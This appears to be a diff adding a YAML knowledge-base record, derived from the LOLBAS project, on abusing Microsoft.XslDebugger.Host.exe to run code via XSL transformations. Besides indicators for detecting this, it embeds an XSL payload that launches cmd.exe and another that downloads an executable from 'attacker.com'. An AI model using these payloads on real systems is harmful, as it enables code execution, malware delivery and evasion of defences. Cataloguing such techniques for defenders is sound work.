@@ -1,0 +1,114 @@
+id: lolbas/T3RoZXJNU0JpbmFyaWVzL01pY3Jvc29mdC5Yc2xEZWJ1Z2dlci5Ib3N0LnltbA/RXhlY3V0ZQ/0
+type: binary
+platform: windows
+name: Microsoft.XslDebugger.Host.exe
+phases:
+- execution
+capabilities:
+- command-execution
+privilege_required: user
+sources:
+- project: LOLBAS
+  upstream_url: https://lolbas-project.github.io
+  license: GPL-3.0
+  upstream_version: 16bf05020c6fb93d37c8fce085508c7eb677c25f
+  last_synced: '2026-12-07'
+aliases:
+- microsoft.xsldebugger.host
+attack_techniques:
+- T1220
+opsec:
+  noise: high
+  triggers: Microsoft.XslDebugger.Host.exe execution outside of devenv.exe parent process
+commands:
+- template: Microsoft.XslDebugger.Host.exe {PATH_ABSOLUTE:.xml} {PATH_ABSOLUTE:.xsl} /enable:all
+  comment: Execute C#/JScript/VBScript code through XML/XSL Transformation.
+references:
+- https://lolbas-project.github.io/lolbas/OtherMSBinaries/Microsoft.XslDebugger.Host/
+tags:
+- windows
+- lolbas
+source_data:
+  LOLBAS:
+    raw:
+      name: Microsoft.XslDebugger.Host.exe
+      category: Execute
+      privileges: User
+      mitre_id: T1220
+      source_file: OtherMSBinaries/Microsoft.XslDebugger.Host.yml
+      command_source_index: 0
+      document_utf8: "---\nName: Microsoft.XslDebugger.Host.exe\nDescription: XSLT Execution Utility included\
+        \ with Visual Studio for debugging XSLT transformations\nAuthor: Noam Pomerantz\nCreated: 2026-04-05\n\
+        Commands:\n  - Command: Microsoft.XslDebugger.Host.exe {PATH_ABSOLUTE:.xml} {PATH_ABSOLUTE:.xsl}\
+        \ /enable:all\n    Description: Execute C#/JScript/VBScript code through XML/XSL Transformation.\n\
+        \    Usecase: Execute arbitrary code and spawn processes through a Microsoft-signed XSLT debugger\
+        \ binary.\n    Category: Execute\n    Privileges: User\n    MitreID: T1220\n    OperatingSystem:\
+        \ Windows\n    Tags:\n      - Execute: XSL\nFull_Path:\n  - Path: C:\\Program Files\\Microsoft\
+        \ Visual Studio\\2022\\Community\\Common7\\IDE\\Xml\\Microsoft.XslDebugger.Host.exe\n  - Path:\
+        \ C:\\Program Files (x86)\\Microsoft Visual Studio\\2022\\Community\\Common7\\IDE\\Xml\\Microsoft.XslDebugger.Host.exe\n\
+        \  - Path: C:\\Program Files\\Microsoft Visual Studio\\2022\\Professional\\Common7\\IDE\\Xml\\\
+        Microsoft.XslDebugger.Host.exe\n  - Path: C:\\Program Files\\Microsoft Visual Studio\\2022\\Enterprise\\\
+        Common7\\IDE\\Xml\\Microsoft.XslDebugger.Host.exe\nCode_Sample:\n  - Code: |-\n      <!-- input.xml\
+        \ -->\n      <?xml version=\"1.0\"?><data>test</data>\n\n      <!-- payload.xsl (Execute) -->\n\
+        \      <?xml version=\"1.0\"?>\n      <xsl:stylesheet version=\"1.0\" xmlns:xsl=\"http://www.w3.org/1999/XSL/Transform\"\
+        \n        xmlns:msxsl=\"urn:schemas-microsoft-com:xslt\" xmlns:user=\"urn:custom\">\n        <msxsl:script\
+        \ language=\"C#\" implements-prefix=\"user\"><![CDATA[\n          public string execute() {\n\
+        \            System.Diagnostics.Process.Start(\"cmd.exe\");\n            return \"done\";\n  \
+        \        }\n        ]]></msxsl:script>\n        <xsl:template match=\"/\"><xsl:value-of select=\"\
+        user:execute()\"/></xsl:template>\n      </xsl:stylesheet>\n\n      <!-- download.xsl (Download)\
+        \ -->\n      <?xml version=\"1.0\"?>\n      <xsl:stylesheet version=\"1.0\" xmlns:xsl=\"http://www.w3.org/1999/XSL/Transform\"\
+        \n        xmlns:msxsl=\"urn:schemas-microsoft-com:xslt\" xmlns:user=\"urn:custom\">\n        <msxsl:script\
+        \ language=\"C#\" implements-prefix=\"user\"><![CDATA[\n          public string download() {\n\
+        \            new System.Net.WebClient().DownloadFile(\"http://attacker.com/payload\", @\"C:\\\
+        Users\\Public\\payload.exe\");\n            return \"done\";\n          }\n        ]]></msxsl:script>\n\
+        \        <xsl:template match=\"/\"><xsl:value-of select=\"user:download()\"/></xsl:template>\n\
+        \      </xsl:stylesheet>\nDetection:\n  - IOC: Microsoft.XslDebugger.Host.exe execution outside\
+        \ of devenv.exe parent process\n  - IOC: Microsoft.XslDebugger.Host.exe with /enable:all command-line\
+        \ argument\n  - IOC: Microsoft.XslDebugger.Host.exe spawning child processes (cmd.exe, powershell.exe)\n\
+        \  - IOC: Microsoft.XslDebugger.Host.exe making outbound HTTP/HTTPS connections\nResources:\n\
+        \  - Link: https://learn.microsoft.com/en-us/dotnet/standard/data/xml/xslt-transformations\n \
+        \ - Link: https://learn.microsoft.com/en-us/dotnet/standard/data/xml/script-blocks-using-msxsl-script\n\
+        Acknowledgement:\n  - Person: Noam\n    Handle: '@pumi96'\n"
+      document_sha256: sha256:3a078d80ea111c0e22a183148ca349729101146f7f1511c6848123866c915647
+    upstream_url: https://lolbas-project.github.io/lolbas/OtherMSBinaries/Microsoft.XslDebugger.Host/
+    upstream_version: 16bf05020c6fb93d37c8fce085508c7eb677c25f
+    last_synced: '2026-12-07'
+enrichment:
+  capabilities:
+  - value: command-execution
+    provenance:
+      type: adapter
+      source: LOLBAS
+      adapter: lolbas@16bf05020c6fb93d37c8fce085508c7eb677c25f
+    confidence:
+      level: high
+  phases:
+  - value: execution
+    provenance:
+      type: adapter
+      source: LOLBAS
+      adapter: lolbas@16bf05020c6fb93d37c8fce085508c7eb677c25f
+    confidence:
+      level: high
+  attack_techniques:
+  - value: T1220
+    provenance:
+      type: upstream
+      source: LOLBAS
+      adapter: lolbas@16bf05020c6fb93d37c8fce085508c7eb677c25f
+    confidence:
+      level: high
+  privilege_required:
+    value: user
+    provenance:
+      type: adapter
+      source: LOLBAS
+      adapter: lolbas@16bf05020c6fb93d37c8fce085508c7eb677c25f
+    confidence:
+      level: high
+_meta:
+  schema_version: 1
+  generated_by: loldex-projection
+  projected_at: '2026-12-07'
+  source_hashes:
+    LOLBAS: sha256:f1a6395bd4dbaf38591a0b61ba3554219fec7b72fdb5b4756c9591cd97ae25f8
